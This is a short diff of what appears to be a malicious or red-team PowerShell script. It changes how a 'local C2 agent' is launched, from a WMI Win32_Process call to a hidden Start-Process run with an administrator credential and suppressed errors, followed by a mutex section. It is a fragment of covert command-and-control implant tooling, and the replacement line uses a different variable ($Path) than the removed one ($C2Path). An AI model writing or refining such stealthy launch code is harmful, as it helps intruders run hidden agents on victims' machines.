@@ -90,9 +90,7 @@ Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{
 } | Out-Null
 
 # Start local C2 agent
-Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{
-    CommandLine = $C2Path
-} | Out-Null
+Start-Process -FilePath $Path -WindowStyle Hidden -Credential $adminCredential -ErrorAction SilentlyContinue
 
 try {
     # ----- Mutex -----
